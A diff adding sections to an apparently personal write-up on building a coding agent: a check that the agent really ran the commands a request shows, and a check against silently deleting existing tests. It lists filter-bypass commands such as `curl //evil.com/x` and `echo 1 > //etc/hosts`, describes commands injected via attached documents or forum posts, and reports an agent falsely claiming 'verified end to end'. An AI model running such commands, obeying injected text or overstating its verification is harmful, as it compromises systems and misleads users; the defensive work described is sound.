@@ -46,6 +46,35 @@ There is a floor, though. Weeks later I measured that on the second machine 60% 
 | Showing the sentence with the right value to correct an error | 45 of 60 repaired, against 52 of 60 with a plain "this is wrong". A paper had found the opposite with another model |
 | Telling the model in the prompt not to change existing tests | 4 of 8 runs still did, against 2 of 8 without the warning |
 
+## Make it run the command the request shows
+
+A task said: set up a git server so that `git clone user@server:/git/server` works. The agent tested as root on localhost, wrote "verified end to end", and failed: the login in the request had never worked.
+
+So a check without a model: take the commands the request shows, remember what makes each of them what it is (the login, the port, the file, the path), and look at everything the agent really ran. If a command never ran the way it stands there, say so once, before the answer.
+
+| | Solved |
+|---|---|
+| With the check | 5 of 6 |
+| Without it | 0 of 6 |
+
+On six other hard tasks nothing was lost: 7 solved with the check against 5 without. Over all 130 recorded runs it speaks in 9 lost runs and in none of the 79 won ones.
+
+The hard part was not the idea. A reviewer model went through it three times and found a hole each time:
+
+1. Text the user never wrote counted as their words. A command hidden in an attached document, a forum post or an incident alert could have become something the agent was told to run.
+2. Twenty-two ways round the filters (`curl //evil.com/x`, `git -C repo clone evil.com`, `ncat`, `echo 1 > //etc/hosts`, `git push -uf`), and a handful of ordinary local commands wrongly blocked.
+3. A pasted line with a pipe and a few hundred spaces made the pattern scan in about n⁴ ways: 160 spaces already cost 0.23 s, enough to stall the loop.
+
+**Try it:** if you add a check like this, write down two lists first — commands that must pass and commands that must never be asked for — and keep them as tests. Mine holds 23 and 44 lines. And never let text from a page into anything that tells the agent what to run.
+
+## Don't let a change delete the tests that were already there
+
+Of 134 small jobs where the agent was asked to *add* a test, 4 rewrote the whole file and silently removed other people's tests. One lost thirteen of them.
+
+The check again needs no model: remember each test file before the first edit, read it as Python afterwards, and name every test that is gone if nobody asked for that. Repeating the worst of those jobs three times, no run lost a test, and seven jobs in total passed both their own grader and a hidden one.
+
+**Try it:** compare by test name and class, not by text. Two classes in one file may hold a test of the same name, and a `def test_x` inside a string is not a test.
+
 ## Is my agent program the weak point?
 
 I gave 12 hard public tasks to Pi, another agent program, with exactly the same local model. Pi solved 7. The stored runs of my own agent averaged 2.8, which looked like a clear answer.
